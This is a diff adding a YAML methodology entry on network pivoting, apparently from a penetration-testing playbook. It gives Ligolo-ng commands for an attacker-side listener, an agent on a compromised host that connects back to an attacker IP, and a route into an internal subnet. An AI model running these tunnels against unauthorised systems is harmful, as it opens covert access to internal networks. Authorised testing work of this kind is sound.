@@ -1,0 +1,36 @@
+id: phase-11-pivoting
+title: Pivoting
+kind: methodology
+description: Establish SOCKS proxies, port forwarding tunnels, and routes into segregated internal networks using Ligolo-ng, Chisel, or SSH.
+order: 11
+techniques:
+  - id: pivot-socks-proxy
+    title: Ligolo-ng / Chisel TUN Pivoting
+    phase: lateral
+    triggers:
+      requiresShell: true
+    commands:
+      - title: Start Ligolo Proxy on Attacker Machine
+        cmd: sudo ligolo-proxy -selfcert -laddr 0.0.0.0:11601
+        note: Attacker listener waiting for pivot agent connection.
+      - title: Run Ligolo Agent on Compromised Target
+        cmd: .\agent.exe -connect {{LHOST|10.10.14.2}}:11601 -ignore-cert
+        note: Connect back from pivot host to attacker machine.
+      - title: Add Route to Internal Subnet on Attacker Machine
+        cmd: sudo ip route add 172.16.20.0/24 dev ligolo
+        note: Route all traffic for internal segment directly through tunnel.
+    produces:
+      - type: internal-subnet-routed
+        title: Internal Subnet Pivot Established
+    edges:
+      - type: leadsTo
+        target: host-disc-syn-sweep
+        note: Discover hosts in newly unlocked internal network segment
+    priority: high
+    prerequisites:
+      - Compromised host with secondary network interface
+    purpose: Create full TUN interface tunnel to send arbitrary Nmap scans and exploit payloads directly into internal networks.
+    whatToLookFor:
+      - '[+] Connection received from agent'
+      - Ping and nmap directly to internal 172.16.x.x IPs from attacker terminal
+triggers: {}
